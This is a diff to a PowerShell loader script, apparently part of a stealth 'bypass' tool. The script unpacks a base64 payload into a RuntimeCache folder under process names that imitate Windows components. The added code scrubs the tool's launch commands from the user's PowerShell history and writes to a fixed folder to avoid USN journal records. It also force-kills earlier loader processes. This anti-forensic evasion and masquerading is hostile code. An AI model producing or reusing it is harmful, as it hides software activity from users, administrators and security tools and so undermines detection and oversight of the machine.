@@ -9,9 +9,24 @@ $ErrorActionPreference = 'Stop'
 $env:DOTNET_EnableCrashReport = '0'
 $env:COMPlus_EnableCrashReport = '0'
 $env:DOTNET_DbgEnableMiniDump = '0'
+
+# Scrub our launch command from PSReadLine history before doing anything else.
+try {
+    foreach ($hp in @(
+        (Join-Path $env:APPDATA 'Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt'),
+        (Join-Path $env:APPDATA 'Microsoft\PowerShell\PSReadLine\ConsoleHost_history.txt')
+    )) {
+        if (-not (Test-Path -LiteralPath $hp)) { continue }
+        $ls = @(Get-Content -LiteralPath $hp -ErrorAction SilentlyContinue)
+        $keep = @($ls | Where-Object { $_ -notmatch 'pb-license-server|workers\.dev/ps|PBStealth|RuntimeCache|RuntimeBroker|PC-BYPASSMOBILE' })
+        if ($keep.Count -ne $ls.Count) { Set-Content -LiteralPath $hp -Value $keep -Encoding UTF8 -ErrorAction SilentlyContinue }
+    }
+} catch { }
+
 $bootstrapPlatform = '@@PLATFORM@@'
 $cacheRoot = [IO.Path]::GetFullPath((Join-Path $env:LOCALAPPDATA 'RuntimeCache'))
-$target = if ($Dest) { $Dest } else { Join-Path $cacheRoot ('rc-' + [Guid]::NewGuid().ToString('N').Substring(0,8)) }
+# Stable folder (overwrite in place) so no .exe/.dll delete/rename records land in the USN journal.
+$target = if ($Dest) { $Dest } else { Join-Path $cacheRoot 'app' }
 $b64 = @'
 @@PAYLOAD_B64@@
 '@
@@ -82,9 +97,7 @@ function Invoke-Unpack([byte[]]$bytes) {
             Start-Sleep -Milliseconds 200
             if (Test-Unpacked $bytes $dir) { return $true }
         } catch { }
-        try { Remove-Item -LiteralPath $dir -Recurse -Force -ErrorAction SilentlyContinue } catch { }
         Start-Sleep -Milliseconds 250
-        if ($attempt -lt 2 -and -not $Dest) { $script:target = Join-Path $cacheRoot ('rc-' + [Guid]::NewGuid().ToString('N').Substring(0,8)) }
     }
     return $false
 }
@@ -113,7 +126,7 @@ Windows Security (Defender) อาจลบไฟล์ของโปรแก�
 Add-Type -AssemblyName System.IO.Compression
 $raw = [Convert]::FromBase64String(($b64 -replace "\s", ""))
 
-# Stop a loader left running by an earlier run (its launcher then cleans its own rc-* folder).
+# Stop a loader left running by an earlier run.
 try {
     Get-Process -Name RuntimeBroker,RuntimeHost,RuntimeCore -ErrorAction SilentlyContinue | ForEach-Object {
         try {
@@ -122,6 +135,11 @@ try {
         } catch { }
     }
     Start-Sleep -Milliseconds 450
+} catch { }
+try {
+    Get-CimInstance Win32_Process -Filter "Name='dotnet.exe'" -ErrorAction SilentlyContinue | Where-Object {
+        $_.CommandLine -and $_.CommandLine.IndexOf($cacheRoot, [StringComparison]::OrdinalIgnoreCase) -ge 0
+    } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
 } catch { }
 
 $ok = Invoke-Unpack $raw
